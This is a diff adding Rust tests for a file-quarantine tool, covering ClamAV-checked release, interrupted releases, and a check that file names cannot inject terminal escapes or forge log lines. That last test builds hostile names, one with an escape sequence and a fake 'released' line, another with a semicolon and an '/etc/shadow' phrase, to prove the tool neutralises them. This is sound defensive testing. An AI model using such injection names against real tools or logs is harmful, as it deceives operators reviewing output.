+        inventory = r.read_str("/var/lib/heimdall-immunity/inventory.json");
+    }
+    let held = hold_each(&r, &files);
+    let index = "/var/lib/heimdall-immunity/immunity.json";
+    let mut es: Vec<serde_json::Value> = serde_json::from_str(&r.read_str(index)).unwrap();
+    for e in &mut es {
+        (e["unscanned"], e["source"], e["status"]) = (true.into(), "containment".into(), "held".into());
+        e.as_object_mut().unwrap().remove("clamav");
+    }
+    r.write(index, serde_json::to_vec(&es).unwrap());
+    r.write("/etc/heimdall/contained", r#"{"reason":"test"}"#);
+    std::fs::remove_file(r.host("/.fake-calls")).unwrap();
+    let release = || r.run(&rust_bin(), &["contain", "release"], &Opts { pid: true, net: true, ..Opts::default() });
+    let o = release();
+    let at = |what: &str| o.stdout.find(what).unwrap_or_else(|| panic!("{what}: {o:?}"));
+    // (rule-me.bin has no proof: it stays, whatever ClamAV says)
+    let asked = at("asking ClamAV about 3 files before they go back, for 4 minutes at most\n");
+    for f in ["notes.txt", "tool.sh"] {
+        assert!(asked < at(&format!("put back {} (proof: ", of(f))) && r.host(&of(f)).exists(), "{o:?}");
+    }
+    at(&format!("still held, for you to judge: {}: ClamAV knows it as Heimdall.Test.Evil: it stays\n", of("evil.bin")));
+    at(&format!("still held, for you to judge: {}\n", of("rule-me.bin")));
+    assert!(
+        o.code == 0 && r.read("/etc/heimdall/contained").is_none() && o.stdout.ends_with("released: Sarina may start again\n"),
+        "{o:?}"
+    );
+    assert_eq!(r.calls().lines().filter(|l| l.starts_with("clamscan ")).count(), 1, "{}", r.calls());
+    assert!(!r.host(&of("evil.bin")).exists() && !r.host(&of("rule-me.bin")).exists(), "{held:?}");
+}
+
+/// A release that is stopped after the file went back and before that is written down: the next one finds it there. Anything else that
+/// is there is somebody's own.
+#[test]
+fn what_a_stopped_release_put_back_is_back() {
+    let r = Root::new("imm-stopped");
+    system(&r);
+    let (path, content) = ("/home/owner/Downloads/stopped", filler("put back"));
+    let immunity = |args: &[&str]| r.run(&rust_bin(), &[&["immunity"][..], args].concat(), &Opts::default());
+    r.write_mode(path, &content, 0o750);
+    assert_eq!(immunity(&["hold", "--reason", "x", path]).code, 0);
+    let (sha, as_long) = (sha_of(content.as_bytes()), filler("not back"));
+    for (what, mode, back) in [("in the way", 0o750, false), (&as_long, 0o750, false), (&content, 0o700, false), (&content, 0o750, true)] {
+        r.write_mode(path, what, mode);
+        let o = immunity(&["release", &sha]);
+        assert_eq!((o.code, o.stdout.contains("released: ")), (i32::from(!back), back), "{what} {mode:o}: {o:?}");
+        assert!(back || o.stderr.contains("file exists (if something is there now, move it away first)"), "{o:?}");
+        assert_eq!(r.read_str(path), what);
+    }
+    assert!(immunity(&["list"]).stdout.contains("released"));
+}
+
+/// HEI-119: an account names its files as it likes. No name does anything to a terminal, makes a line of its own, or passes for what
+/// Heimdall says of another file.
+#[test]
+fn a_name_makes_no_line_of_its_own() {
+    let r = Root::new("imm-names");
+    system(&r);
+    let odd = "/home/owner/Downloads/a\u{1b}[2K\nheimdalld immunity: released: b";
+    let (file, content) = (r.host(odd), filler("an odd name"));
+    std::fs::write(&file, &content).unwrap();
+    let shown = r"/home/owner/Downloads/a\x1b[2K\nheimdalld immunity: released: b";
+    let immunity = |args: &[&str], o: &Opts| r.run(&rust_bin(), &[&["immunity"][..], args].concat(), o);
+    let o = immunity(&["hold", "--reason", "odd", odd], &Opts::default());
+    assert!(o.code == 0 && !file.exists() && !format!("{}{}", o.stdout, o.stderr).contains('\u{1b}'), "{o:?}");
+    let list = immunity(&["list"], &Opts::default());
+    assert!(list.stdout.contains(&format!("{shown}: odd")) && !list.stdout.contains('\u{1b}'), "{list:?}");
+    assert!(!list.stdout.lines().any(|l| l.starts_with("heimdalld immunity: ")), "{list:?}");
+    // (what is there by now is somebody's own)
+    std::fs::write(&file, "in the way").unwrap();
+    let sha = sha_of(content.as_bytes());
+    let o = immunity(&["release", &sha], &Opts::default());
+    assert!(o.code == 1 && o.stderr.lines().count() == 1 && o.stderr.starts_with(&format!("heimdalld immunity: {shown}: open ")), "{o:?}");
+    std::fs::remove_file(&file).unwrap();
+    let o = immunity(&["release", &sha], &Opts::default());
+    assert_eq!((o.code, o.stdout), (0, format!("released: {shown}\n")), "{}", o.stderr);
+    assert_eq!(std::fs::read_to_string(&file).unwrap(), content);
+
+    // a copy that stays where it is, named like the words around it
+    let sly = "/opt/one; /etc/shadow was not moved: x";
+    r.write(sly, filler("a mount of its own")).write("/data/one", filler("a mount of its own"));
+    let mount = Opts { setup: format!("mount --bind \"$R/data/one\" \"$R{sly}\"\n"), ..Opts::default() };
+    assert_eq!(immunity(&["hold", "--reason", "odd", sly], &mount).code, 1);
+    let mut es: Vec<serde_json::Value> = serde_json::from_str(&r.read_str("/var/lib/heimdall-immunity/immunity.json")).unwrap();
+    let e = es.iter_mut().find(|e| e["original"] == sly).unwrap();
+    let left = e["left_in_place"].as_str().unwrap();
+    assert!(!left.contains(';') || left.contains('"'), "{left}");
 }
